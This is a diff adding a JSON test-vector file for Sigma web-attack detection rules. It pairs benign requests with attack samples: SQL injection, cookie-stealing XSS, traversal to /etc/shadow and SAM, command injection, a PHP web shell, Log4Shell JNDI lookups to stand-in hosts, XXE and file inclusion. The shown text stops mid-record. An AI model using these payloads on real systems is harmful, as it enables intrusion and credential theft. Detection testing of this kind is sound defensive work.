@@ -1,0 +1,1467 @@
+{
+  "generated_from": "12 Sigma rules",
+  "rulepack_version": 1,
+  "vectors": [
+    {
+      "expect_class": "sqli",
+      "expect_rule": "SQL Injection Attempt",
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:positive:0",
+      "owner": "SQL Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "sqli"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "SQL Injection Attempt"
+      ],
+      "text": "GET /rest/products/search?q=1 union select 1,2,3 HTTP/1.1"
+    },
+    {
+      "expect_class": "sqli",
+      "expect_rule": "SQL Injection Attempt",
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:positive:1",
+      "owner": "SQL Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "sqli"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "SQL Injection Attempt"
+      ],
+      "text": "GET /rest/products/search?q=1' OR '1'='1 HTTP/1.1"
+    },
+    {
+      "expect_class": "sqli",
+      "expect_rule": "SQL Injection Attempt",
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:positive:2",
+      "owner": "SQL Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "sqli"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "SQL Injection Attempt"
+      ],
+      "text": "GET /login?u=admin'-- HTTP/1.1"
+    },
+    {
+      "expect_class": "sqli",
+      "expect_rule": "SQL Injection Attempt",
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:positive:3",
+      "owner": "SQL Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "sqli"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "SQL Injection Attempt"
+      ],
+      "text": "POST /api/report?d=1; DROP TABLE users HTTP/1.1"
+    },
+    {
+      "expect_class": "sqli",
+      "expect_rule": "SQL Injection Attempt",
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:positive:4",
+      "owner": "SQL Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "sqli"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "SQL Injection Attempt"
+      ],
+      "text": "GET /p?id=1'; WAITFOR DELAY '0:0:5'-- HTTP/1.1"
+    },
+    {
+      "expect_class": "sqli",
+      "expect_rule": "SQL Injection Attempt",
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:positive:5",
+      "owner": "SQL Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "sqli"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "SQL Injection Attempt"
+      ],
+      "text": "GET /s?q=1%27%20OR%20%271%27=%271 HTTP/1.1"
+    },
+    {
+      "expect_class": "sqli",
+      "expect_rule": "SQL Injection Attempt",
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:positive:6",
+      "owner": "SQL Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "sqli"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "SQL Injection Attempt"
+      ],
+      "text": "GET /s?q=1%20union%20select%201 HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:0",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.html HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:1",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/app.js HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:2",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /rest/user/login HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:3",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /api/orders?status=shipped HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:4",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /products?category=unionized-labor HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:5",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /blog/2026/class-reunion-photos HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:6",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /church/communion-times HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0001-4c00-9a01-soc0000000001:negative:7",
+      "owner": "SQL Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /api/credit-unions?state=CA HTTP/1.1"
+    },
+    {
+      "expect_class": "xss",
+      "expect_rule": "Cross-Site Scripting Attempt",
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:positive:0",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "xss"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Cross-Site Scripting Attempt"
+      ],
+      "text": "GET /search?q=<script>alert(1)</script> HTTP/1.1"
+    },
+    {
+      "expect_class": "xss",
+      "expect_rule": "Cross-Site Scripting Attempt",
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:positive:1",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "xss"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Cross-Site Scripting Attempt"
+      ],
+      "text": "GET /p?next=javascript:alert(document.cookie) HTTP/1.1"
+    },
+    {
+      "expect_class": "xss",
+      "expect_rule": "Cross-Site Scripting Attempt",
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:positive:2",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "xss"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Cross-Site Scripting Attempt"
+      ],
+      "text": "GET /profile?bio=<svg onload=alert(1)> HTTP/1.1"
+    },
+    {
+      "expect_class": "xss",
+      "expect_rule": "Cross-Site Scripting Attempt",
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:positive:3",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "xss"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Cross-Site Scripting Attempt"
+      ],
+      "text": "GET /x?y=<img src=x onerror=alert(1)> HTTP/1.1"
+    },
+    {
+      "expect_class": "xss",
+      "expect_rule": "Cross-Site Scripting Attempt",
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:positive:4",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "xss"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Cross-Site Scripting Attempt"
+      ],
+      "text": "GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:negative:0",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.html HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:negative:1",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /docs/javascript-guide HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:negative:2",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/onload-handler.js HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0002-4c00-9a01-soc0000000002:negative:3",
+      "owner": "Cross-Site Scripting Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /api/comment HTTP/1.1"
+    },
+    {
+      "expect_class": "path_traversal",
+      "expect_rule": "Path Traversal Attempt",
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:positive:0",
+      "owner": "Path Traversal Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "path_traversal"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Path Traversal Attempt"
+      ],
+      "text": "GET /ftp/../../../../etc/hosts HTTP/1.1"
+    },
+    {
+      "expect_class": "path_traversal",
+      "expect_rule": "Path Traversal Attempt",
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:positive:1",
+      "owner": "Path Traversal Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "path_traversal"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Path Traversal Attempt"
+      ],
+      "text": "GET /view?f=..\\..\\windows\\system32\\config\\sam HTTP/1.1"
+    },
+    {
+      "expect_class": "path_traversal",
+      "expect_rule": "Path Traversal Attempt",
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:positive:2",
+      "owner": "Path Traversal Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "path_traversal"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Path Traversal Attempt"
+      ],
+      "text": "GET /f?p=%2e%2e%2f%2e%2e%2fboot.ini HTTP/1.1"
+    },
+    {
+      "expect_class": "path_traversal",
+      "expect_rule": "Path Traversal Attempt",
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:positive:3",
+      "owner": "Path Traversal Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "path_traversal"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Path Traversal Attempt"
+      ],
+      "text": "GET /read?file=/proc/self/environ HTTP/1.1"
+    },
+    {
+      "expect_class": "path_traversal",
+      "expect_rule": "Path Traversal Attempt",
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:positive:4",
+      "owner": "Path Traversal Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "path_traversal"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Path Traversal Attempt"
+      ],
+      "text": "GET /f?p=..%2f..%2fetc%2fhosts HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:negative:0",
+      "owner": "Path Traversal Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.html HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:negative:1",
+      "owner": "Path Traversal Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/img/logo.png HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:negative:2",
+      "owner": "Path Traversal Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /developers/docs HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:negative:3",
+      "owner": "Path Traversal Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /api/upload HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:negative:4",
+      "owner": "Path Traversal Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/../assets/app.js HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:negative:5",
+      "owner": "Path Traversal Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /downloads/v1.2.3/installer.pkg HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:negative:6",
+      "owner": "Path Traversal Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /media/2026/09/photo.1234.jpg HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "Credential or Secret Exposure",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:0",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access",
+        "path_traversal"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Credential or Secret Exposure",
+        "Path Traversal Attempt"
+      ],
+      "text": "GET /ftp/../../../../etc/passwd HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "Credential or Secret Exposure",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:1",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Credential or Secret Exposure"
+      ],
+      "text": "GET /view?f=/etc/shadow HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "Credential or Secret Exposure",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:2",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Credential or Secret Exposure"
+      ],
+      "text": "POST /upload key=-----BEGIN RSA PRIVATE KEY----- HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "Credential or Secret Exposure",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:3",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Credential or Secret Exposure"
+      ],
+      "text": "GET /debug?token=AKIAIOSFODNN7EXAMPLE HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "Credential or Secret Exposure",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:4",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Credential or Secret Exposure"
+      ],
+      "text": "GET /config?db=jdbc:mysql://db/app HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "Credential or Secret Exposure",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:5",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Credential or Secret Exposure"
+      ],
+      "text": "GET /config?c=Data Source=db;password=hunter2 HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "Credential or Secret Exposure",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:6",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Credential or Secret Exposure"
+      ],
+      "text": "GET /f?p=%2Fetc%2Fpasswd HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:negative:0",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.html HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:negative:1",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /account/settings HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:negative:2",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/style.css HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:negative:3",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /login HTTP/1.1 body=username=bob&password=hunter2"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:negative:4",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /api/session HTTP/1.1 body=email=a@b.c&password=s3cret"
+    },
+    {
+      "expect_class": "cmd_injection",
+      "expect_rule": "OS Command Injection Attempt",
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:positive:0",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "OS Command Injection Attempt"
+      ],
+      "text": "GET /ping?host=127.0.0.1;cat /etc/hosts HTTP/1.1"
+    },
+    {
+      "expect_class": "cmd_injection",
+      "expect_rule": "OS Command Injection Attempt",
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:positive:1",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "OS Command Injection Attempt"
+      ],
+      "text": "GET /run?c=$(whoami) HTTP/1.1"
+    },
+    {
+      "expect_class": "cmd_injection",
+      "expect_rule": "OS Command Injection Attempt",
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:positive:2",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "OS Command Injection Attempt"
+      ],
+      "text": "GET /x?y=`id` HTTP/1.1"
+    },
+    {
+      "expect_class": "cmd_injection",
+      "expect_rule": "OS Command Injection Attempt",
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:positive:3",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "OS Command Injection Attempt"
+      ],
+      "text": "GET /admin?cmd=cmd.exe /c dir HTTP/1.1"
+    },
+    {
+      "expect_class": "cmd_injection",
+      "expect_rule": "OS Command Injection Attempt",
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:positive:4",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "OS Command Injection Attempt"
+      ],
+      "text": "POST /exec payload=/bin/sh -c uname HTTP/1.1"
+    },
+    {
+      "expect_class": "cmd_injection",
+      "expect_rule": "OS Command Injection Attempt",
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:positive:5",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "OS Command Injection Attempt"
+      ],
+      "text": "GET /ping?h=127.0.0.1%3Bcat%20/etc/hosts HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:negative:0",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.html HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:negative:1",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /api/systems HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:negative:2",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/id-card.png HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0005-4c00-9a01-soc0000000005:negative:3",
+      "owner": "OS Command Injection Attempt",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /api/checkout HTTP/1.1"
+    },
+    {
+      "expect_class": "webshell",
+      "expect_rule": "Web Shell Upload or Invocation",
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:positive:0",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "positive",
+      "python_classes": [
+        "webshell"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Web Shell Upload or Invocation"
+      ],
+      "text": "GET /uploads/c99.php?act=ls HTTP/1.1"
+    },
+    {
+      "expect_class": "webshell",
+      "expect_rule": "Web Shell Upload or Invocation",
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:positive:1",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "positive",
+      "python_classes": [
+        "cmd_injection",
+        "webshell"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "OS Command Injection Attempt",
+        "Web Shell Upload or Invocation"
+      ],
+      "text": "POST /upload.php body=<?php system($_GET['c']); ?> HTTP/1.1"
+    },
+    {
+      "expect_class": "webshell",
+      "expect_rule": "Web Shell Upload or Invocation",
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:positive:2",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "positive",
+      "python_classes": [
+        "webshell"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Web Shell Upload or Invocation"
+      ],
+      "text": "POST /x.php c=eval($_POST['a']) HTTP/1.1"
+    },
+    {
+      "expect_class": "webshell",
+      "expect_rule": "Web Shell Upload or Invocation",
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:positive:3",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "positive",
+      "python_classes": [
+        "webshell"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Web Shell Upload or Invocation"
+      ],
+      "text": "GET /tmp/shell.jsp HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:negative:0",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.php HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:negative:1",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /wp-admin/admin-ajax.php HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:negative:2",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /api/upload HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:negative:3",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/main.css HTTP/1.1"
+    },
+    {
+      "expect_class": "exploit_public_app",
+      "expect_rule": "Public Application Exploitation",
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:positive:0",
+      "owner": "Public Application Exploitation",
+      "polarity": "positive",
+      "python_classes": [
+        "exploit_public_app"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Public Application Exploitation"
+      ],
+      "text": "GET /?x=${jndi:ldap://198.51.100.5/a} HTTP/1.1"
+    },
+    {
+      "expect_class": "exploit_public_app",
+      "expect_rule": "Public Application Exploitation",
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:positive:1",
+      "owner": "Public Application Exploitation",
+      "polarity": "positive",
+      "python_classes": [
+        "exploit_public_app"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Public Application Exploitation"
+      ],
+      "text": "GET / HTTP/1.1 User-Agent: ${jndi:rmi://evil.example/x}"
+    },
+    {
+      "expect_class": "exploit_public_app",
+      "expect_rule": "Public Application Exploitation",
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:positive:2",
+      "owner": "Public Application Exploitation",
+      "polarity": "positive",
+      "python_classes": [
+        "exploit_public_app",
+        "file_inclusion"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Local or Remote File Inclusion",
+        "Public Application Exploitation"
+      ],
+      "text": "POST /xml body=<!ENTITY xxe SYSTEM \"file:///etc/hosts\"> HTTP/1.1"
+    },
+    {
+      "expect_class": "exploit_public_app",
+      "expect_rule": "Public Application Exploitation",
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:positive:3",
+      "owner": "Public Application Exploitation",
+      "polarity": "positive",
+      "python_classes": [
+        "exploit_public_app"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Public Application Exploitation"
+      ],
+      "text": "GET /dir?filter=*)(uid=* HTTP/1.1"
+    },
+    {
+      "expect_class": "exploit_public_app",
+      "expect_rule": "Public Application Exploitation",
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:positive:4",
+      "owner": "Public Application Exploitation",
+      "polarity": "positive",
+      "python_classes": [
+        "exploit_public_app"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Public Application Exploitation"
+      ],
+      "text": "GET /?x=%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:negative:0",
+      "owner": "Public Application Exploitation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.html HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:negative:1",
+      "owner": "Public Application Exploitation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /api/entities HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:negative:2",
+      "owner": "Public Application Exploitation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /api/xml/import HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0007-4c00-9a01-soc0000000007:negative:3",
+      "owner": "Public Application Exploitation",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /assets/app.js HTTP/1.1"
+    },
+    {
+      "expect_class": "file_inclusion",
+      "expect_rule": "Local or Remote File Inclusion",
+      "id": "5f1a2b30-0008-4c00-9a01-soc0000000008:positive:0",
+      "owner": "Local or Remote File Inclusion",
+      "polarity": "positive",
+      "python_classes": [
+        "file_inclusion"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Local or Remote File Inclusion"
+      ],
+      "text": "GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1"
+    },
+    {
+      "expect_class": "file_inclusion",
+      "expect_rule": "Local or Remote File Inclusion",
+      "id": "5f1a2b30-0008-4c00-9a01-soc0000000008:positive:1",
+      "owner": "Local or Remote File Inclusion",
+      "polarity": "positive",
+      "python_classes": [
+        "file_inclusion"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Local or Remote File Inclusion"
+      ],
+      "text": "GET /load?f=file:///etc/hosts HTTP/1.1"
+    },
+    {
+      "expect_class": "file_inclusion",
